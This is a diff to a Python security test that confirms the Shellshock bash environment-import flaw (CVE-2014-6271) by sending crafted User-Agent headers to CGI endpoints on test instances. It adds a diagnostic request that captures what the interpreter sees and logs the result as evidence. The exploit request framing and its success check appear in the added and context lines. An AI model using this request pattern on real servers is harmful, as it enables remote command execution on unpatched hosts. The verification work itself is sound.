@@ -99,16 +99,27 @@ class P5VulnerableTests(P5Base):
         for instance in [self.a, self.b]:
             self.enable(instance)
             self.assertEqual(self.sentinel(instance), b"")
+            # Bounded in-guest diagnostic (ladder methodology): the sh CGI
+            # records what User-Agent a CGI interpreter actually SEES, so the
+            # sentinel distinguishes 'header never delivered to the CGI env'
+            # from 'delivery happened but the import never fired'.
+            ua_dump = (b"POST /cgi-bin/sh HTTP/1.0\r\nUser-Agent: "
+                       + P5_EXPLOIT_UA + b"\r\nContent-Length: 0\r\n\r\n")
+            self.exploit(instance, bounded("P5 UA env dump", ua_dump))
+            observed = self.sentinel(instance)
+            self.assertEqual(self.sentinel(instance), b"")
             body = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: "
                     + P5_EXPLOIT_UA + b"\r\n\r\n")
             status, reply = self.exploit(instance, bounded("P5 UA injection", body))
             sentinel = self.sentinel(instance)
             self.assertTrue(sentinel.startswith(b"uid="),
                             "the injected command never ran inside the service; "
-                            f"status {status!r} reply {reply[:160]!r}")
+                            f"status {status!r} reply {reply[:160]!r} "
+                            f"sh-observed-UA {observed[:120]!r}")
             evidence.append(dict(principal=instance[1].principal,
                                  status=status.decode(),
-                                 sentinel_uid=sentinel.decode()[:16]))
+                                 sentinel_uid=sentinel.decode()[:16],
+                                 sh_observed_ua=observed[:60].decode()))
         self.record("p5_cve_2014_6271_rce",
                     exploit_result="SUCCEEDED", evidence=evidence,
                     note="bash env-import executes the injected command at "
